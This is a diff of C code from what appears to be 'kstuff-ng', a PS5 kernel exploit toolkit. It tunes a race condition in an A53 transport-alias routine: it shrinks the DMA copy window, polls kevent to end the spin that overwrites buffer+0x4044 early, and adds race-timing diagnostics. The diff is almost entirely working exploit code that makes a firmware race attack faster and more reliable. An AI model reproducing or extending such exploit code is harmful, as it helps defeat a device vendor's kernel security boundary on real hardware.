@@ -22,6 +22,14 @@
 #include <ps5/kernel.h>
 #include "utils.h"
 
+#ifndef ALIAS_RACE_GRACE_MS
+#define ALIAS_RACE_GRACE_MS 10
+#endif
+#ifndef ALIAS_RACE_COPY_SIZE
+#define ALIAS_RACE_COPY_SIZE 0x2000ULL
+#endif
+
+
 
 #define DECI5S_MAGIC        0x73354450U
 #define DECI5S_SRC_KERNEL   0x80FF0180U
@@ -2818,17 +2826,45 @@ int a53_transport_alias_send_1423(const void *request, uint32_t request_size,
         int events = 0;
         memset(&event, 0, sizeof(event));
         if (spin_ms) {
-            /* Keep overwriting the builder word for the whole race window.
-             * Do not stop at an early kqueue readability notification: the
-             * A53 builder may not have consumed buffer+0x4044 yet. */
-            const uint64_t end = alias_1423_now_ms() + spin_ms;
+            /* Keep overwriting the builder word until the coredump event is
+             * readable, then for a short grace window so the command-2
+             * response builder has consumed buffer+0x4044. The stock loop
+             * spun the full 8000 ms window even though the event is already
+             * readable after ~1.0 s with the 0x2000-byte copy window. */
+            const uint64_t grace_ms = ALIAS_RACE_GRACE_MS;
+            const uint64_t spin_start = alias_1423_now_ms();
+            const uint64_t end = spin_start + spin_ms;
+            const struct timespec poll_ts = {0, 0};
+            uint64_t event_ms = 0, last_poll = 0;
+            const char* end_reason = "window";
             do {
                 if (kernel_copyin(&spin_val, buffer + spin_off,
                                   sizeof(spin_val)) != 0)
                     break;
+                const uint64_t now = alias_1423_now_ms();
+                if (events == 0 && now - last_poll >= 5) {
+                    last_poll = now;
+                    const int ev = kevent(kq, NULL, 0, &event, 1, &poll_ts);
+                    if (ev > 0 || (ev < 0 && errno != EINTR)) {
+                        events = ev;
+                        event_ms = now - spin_start;
+                    }
+                }
+                if (events != 0 && now - spin_start >= event_ms + grace_ms) {
+                    end_reason = "grace";
+                    break;
+                }
             } while (alias_1423_now_ms() < end);
-        }
-        {
+            const uint64_t spin_end_ms = alias_1423_now_ms() - spin_start;
+            if (events == 0) {
+                const struct timespec timeout = {15, 0};
+                events = kevent_retry_eintr(kq, NULL, 0, &event, 1, &timeout);
+            }
+            klog_printf("kstuff-ng: DIAG RACE spin_off=0x%x max_ms=%u end=%s "
+                        "event_ms=%lu spin_end_ms=%lu events=%d\n",
+                        spin_off, (unsigned)spin_ms, end_reason,
+                        (unsigned long)event_ms, (unsigned long)spin_end_ms, events);
+        } else {
             const struct timespec timeout = {15, 0};
             events = kevent_retry_eintr(kq, NULL, 0, &event, 1, &timeout);
         }
@@ -2929,9 +2965,14 @@ int a53_transport_alias_race_1423(uint64_t target_va, uint32_t command_no) {
     /* Command 1 must give the host time to start spinning on 0x4044 before
      * the command-2 response builder reads that word. Copy the loaded A53
      * image (0x171140 bytes, landing in the safe gap at 0x88271140 instead
-     * of the old 0x8000-byte copy, which lost the race under load. */
+     * of the old 0x8000-byte copy, which lost the race under load. The copy
+     * window is configurable; 0x2000 bytes is enough to cover the builder
+     * read at 0x4044 and cuts each race event from ~2.9 s to ~1.0 s. */
     const uint64_t offset = (0x88100000ULL - state.ds_va);
-    const uint64_t last = 0x171140ULL;
+    const uint64_t last = ALIAS_RACE_COPY_SIZE;
+    _Static_assert(ALIAS_RACE_COPY_SIZE >= 0x2000ULL &&
+                   ALIAS_RACE_COPY_SIZE <= 0x171140ULL,
+                   "alias-1423 race copy window size");
     scratch_offset = (A53_DMA_BASE_PA + 0x14000ULL) - state.ds_va;
     if (kernel_copyin(&scratch_offset, state.fields, 8) != 0 ||
         kernel_copyin(&ring_size, state.fields + 8, 8) != 0 ||
